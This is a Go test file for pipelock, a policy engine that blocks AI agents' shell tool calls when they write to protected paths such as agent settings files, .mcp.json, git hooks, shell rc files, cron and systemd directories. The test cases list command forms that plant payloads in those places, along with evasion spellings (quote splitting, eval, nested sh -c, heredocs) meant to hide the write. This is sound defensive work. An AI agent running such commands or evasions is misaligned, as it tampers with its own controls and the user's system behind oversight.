@@ -1,0 +1,216 @@
+// Copyright 2026 Josh Waldrep
+// SPDX-License-Identifier: Apache-2.0
+
+package policy
+
+import (
+	"fmt"
+	"slices"
+	"testing"
+
+	"github.com/luckyPipewrench/pipelock/internal/config"
+)
+
+func assertShellBlocked(t *testing.T, pc *Config, cmd string) {
+	t.Helper()
+	v := toolCallVerdict(t, pc, "bash", map[string]any{"command": cmd})
+	if v.Action != config.ActionBlock {
+		t.Errorf("%q: action=%q rules=%v", cmd, v.Action, v.Rules)
+	}
+}
+
+func assertShellUnmatched(t *testing.T, pc *Config, cmd string) {
+	t.Helper()
+	v := toolCallVerdict(t, pc, "bash", map[string]any{"command": cmd})
+	for _, r := range v.Rules {
+		if r == "Agent Control File Write via Command" || r == "Protected Path Write via Command" || r == incompletePairCheckRule {
+			t.Errorf("%q: unexpected match: rules=%v", cmd, v.Rules)
+			return
+		}
+	}
+}
+
+// TestCommandWriteTargetsReviewForms covers the forms a text pattern missed
+// or misread: an attached git config -f operand, a protected link source,
+// --target-directory after operands, and moves and links of protected
+// sources.
+func TestCommandWriteTargetsReviewForms(t *testing.T) {
+	pc := credentialRelocationConfig(t)
+	for _, cmd := range []string{
+		`git config -f.git/config core.hooksPath hooks`,
+		`git config --file=.git/config core.hooksPath hooks`,
+		`ln -s .envrc envrc-link`,
+		`mv .claude/settings.json backup`,
+		`mv .git/hooks/pre-commit /tmp/hook`,
+		`mv -f .mcp.json /tmp/`,
+		`cp -rs .claude alias`,
+		`cp --symbolic-link -r ~/.codex alias`,
+		`rm .claude/settings.json`,
+		`rm -rf .claude`,
+		`rm -rf .git/hooks`,
+		`unlink .envrc`,
+		`chmod +x .git/hooks/pre-commit`,
+		`chmod -w .claude/settings.json`,
+		`truncate -s 0 .claude/settings.json`,
+	} {
+		t.Run(cmd, func(t *testing.T) { assertShellBlocked(t, pc, cmd) })
+	}
+	for _, cmd := range []string{
+		`cp /tmp/other .claude/settings.json --target-directory /tmp/backups`,
+		`cp /tmp/other .claude/settings.json -t /tmp/backups`,
+		`cp .claude/settings.json backup`,
+		`cp -r .claude backup`,
+		`ln -s .envrc.example alias`,
+		`mkdir -p .claude`,
+		`git config --unset core.hooksPath`,
+	} {
+		t.Run("allowed/"+cmd, func(t *testing.T) { assertShellUnmatched(t, pc, cmd) })
+	}
+}
+
+// TestCommandWriteDestinations covers destination forms of every protected
+// family: redirects, target-directory options, link, rsync, download and
+// extraction outputs.
+func TestCommandWriteDestinations(t *testing.T) {
+	pc := credentialRelocationConfig(t)
+	targets := []string{"/etc/systemd/system/job", ".bashrc", "~/.zshrc", ".envrc", "$HOME/.claude/settings.json", ".git/hooks/pre-commit", "/etc/cron.d/job"}
+	forms := []string{
+		"echo x >%s", "echo x>>%s", "echo x >|%s", "echo x >'%s'", "echo x &>%s",
+		"cp --target-directory=%s payload", "cp --target-directory %s payload", "cp -t %s payload", "cp -rt %s a b", "mv -t %s payload", "install -t %s payload",
+		"cp payload %s -f", "link payload %s", "rsync payload %s", "rsync -a src/ %s", "rsync payload %s && echo ok",
+		"curl -o %s https://e.test/x", "curl -sSLo %s https://e.test/x", "curl --output=%s https://e.test/x", "curl https://e.test/x --output %s",
+		"wget -O %s https://e.test/x", "wget --output-document=%s https://e.test/x",
+		"tar -xf archive -C %s", "tar xf archive -C %s", "tar --extract -f archive --directory=%s", "unzip archive -d %s", "unzip -o archive -d %s",
+		"sort -o %s input", "dd if=payload of=%s", "tee -a %s", "echo x | sponge %s",
+	}
+	for _, target := range targets {
+		for _, form := range forms {
+			cmd := fmt.Sprintf(form, target)
+			t.Run(cmd, func(t *testing.T) { assertShellBlocked(t, pc, cmd) })
+		}
+	}
+	for _, cmd := range []string{
+		"cat .bashrc", "rsync .bashrc backup/", "rsync -a .claude/hooks/ /tmp/hooks-copy", "curl -o out.html https://e.test/.bashrc",
+		"wget -O page.html https://e.test/x", "tar -cf backup.tar -C .claude/hooks .", "tar -tf archive", "unzip -l archive",
+		"link a b", "echo x >notes.md", "curl -o /tmp/x https://e.test/x", "cp ~/.bashrc /tmp/backup", "mv ~/.zshrc ~/.zshrc.old",
+		"echo x > .bashrc.bak", "sort .bashrc", "grep -r hooksPath .git/hooks", "diff .envrc .envrc.example",
+	} {
+		t.Run("allowed/"+cmd, func(t *testing.T) { assertShellUnmatched(t, pc, cmd) })
+	}
+}
+
+// TestCommandWriteTargetsSpellings checks that wrappers, nested scripts,
+// quoting and earlier cd commands do not hide the command that writes.
+func TestCommandWriteTargetsSpellings(t *testing.T) {
+	pc := credentialRelocationConfig(t)
+	for _, cmd := range []string{
+		`c""p payload .envrc`,
+		`\cp payload .envrc`,
+		`/bin/cp payload .envrc`,
+		`sudo -u root cp payload .envrc`,
+		`env -i PATH=/bin cp payload .envrc`,
+		`env -S 'cp payload .envrc'`,
+		`timeout 5 cp payload .envrc`,
+		`nice -n 5 nohup cp payload .envrc`,
+		`xargs -I{} cp {} .claude/settings.json`,
+		`bash -lc "cp payload .envrc"`,
+		`sh -c 'sh -c "echo x > .envrc"'`,
+		`eval "cp payload .envrc"`,
+		`echo $(cp payload .envrc)`,
+		"echo `cp payload .envrc`",
+		`echo x > >(tee .envrc)`,
+		`cd .claude && cp /tmp/payload settings.json`,
+		`cd .git && cp /tmp/payload hooks/pre-commit`,
+		`git -C .claude mv x settings.json`,
+		`find . -name x -exec cp {} .envrc \;`,
+		"cat <<'EOF' > .envrc\nexport X=1\nEOF",
+		"cat <<EOF\ncp payload safe\nEOF\ncp payload .envrc",
+		`for f in a b; do cp $f .envrc; done`,
+		`{ cp payload .envrc; }`,
+		`(cp payload .envrc)`,
+		`X=1 cp payload .envrc`,
+		`cp payload .env""rc`,
+		`cp payload '.claude/settings.json'`,
+	} {
+		t.Run(cmd, func(t *testing.T) { assertShellBlocked(t, pc, cmd) })
+	}
+	for _, cmd := range []string{
+		"cat <<EOF\ncp payload .envrc\nEOF",
+		`echo "cp payload .envrc"`,
+		`printf '%s\n' '.claude/settings.json' > notes.txt`,
+		`cp notes.md docs # > .envrc`,
+		`git log -- .claude/settings.json`,
+		`ls -la .claude/hooks`,
+	} {
+		t.Run("allowed/"+cmd, func(t *testing.T) { assertShellUnmatched(t, pc, cmd) })
+	}
+}
+
+// TestCommandWriteTargetsUnknownWriters checks that a protected path handed
+// to a program whose writes the text cannot show is an incomplete check, not
+// a pass.
+func TestCommandWriteTargetsUnknownWriters(t *testing.T) {
+	pc := credentialRelocationConfig(t)
+	pc.IncompleteAction = config.ActionBlock
+	for _, cmd := range []string{
+		`python3 edit.py .claude/settings.json`,
+		`python3 -c "open('.envrc','w').write('x')"`,
+		`node -e "require('fs').writeFileSync('.git/hooks/pre-commit','x')"`,
+		`vim .claude/settings.json`,
+		`some-tool --config=.mcp.json`,
+		`perl -e 'print 1' .envrc`,
+	} {
+		t.Run(cmd, func(t *testing.T) {
+			v := toolCallVerdict(t, pc, "bash", map[string]any{"command": cmd})
+			if !slices.Contains(v.IncompleteRules, "Agent Control File Write via Command") || v.Action != config.ActionBlock {
+				t.Errorf("action=%q rules=%v incomplete=%v", v.Action, v.Rules, v.IncompleteRules)
+			}
+		})
+	}
+	for _, cmd := range []string{
+		`perl -pi -e 's/a/b/' .envrc`,
+		`awk -i inplace '{print}' .envrc`,
+		`yq -i '.a = 1' .claude/settings.json`,
+	} {
+		t.Run("in-place/"+cmd, func(t *testing.T) {
+			v := toolCallVerdict(t, pc, "bash", map[string]any{"command": cmd})
+			if !slices.Contains(v.Rules, "Agent Control File Write via Command") || len(v.IncompleteRules) != 0 {
+				t.Errorf("want a definite match: rules=%v incomplete=%v", v.Rules, v.IncompleteRules)
+			}
+		})
+	}
+	for _, cmd := range []string{`python3 edit.py notes.md`, `awk '{print}' .envrc`, `jq . .claude/settings.json`} {
+		t.Run("allowed/"+cmd, func(t *testing.T) { assertShellUnmatched(t, pc, cmd) })
+	}
+}
+
+func TestCommandWriteTargetsGitTool(t *testing.T) {
+	pc := credentialRelocationConfig(t)
+	for _, args := range []map[string]any{
+		{"args": []string{"config", "-f.git/config", "core.hooksPath", "x"}},
+		{"args": "mv .claude/settings.json backup"},
+		{"command": "git -C repo config core.hooksPath hooks"},
+	} {
+		t.Run(fmt.Sprint(args), func(t *testing.T) {
+			v := toolCallVerdict(t, pc, "git", args)
+			if v.Action != config.ActionBlock {
+				t.Errorf("action=%q rules=%v", v.Action, v.Rules)
+			}
+		})
+	}
+}
+
+func TestExtractCommandWriteTargetsBounds(t *testing.T) {
+	nested := "cp payload .envrc"
+	for range maxCommandWriteDepth + 2 {
+		nested = fmt.Sprintf("sh -c %q", nested)
+	}
+	set := extractCommandWriteTargets([]string{nested}, false)
+	if !set.partial || !slices.Contains(set.possible, ".envrc") {
+		t.Fatalf("over-deep nesting must leave its words as possible targets: %+v", set)
+	}
+	set = extractCommandWriteTargets([]string{`cp payload ".envrc`}, false)
+	if !set.partial || !slices.Contains(set.possible, ".envrc") {
+		t.Fatalf("an open quote must leave its words as possible targets: %+v", set)
+	}
+}
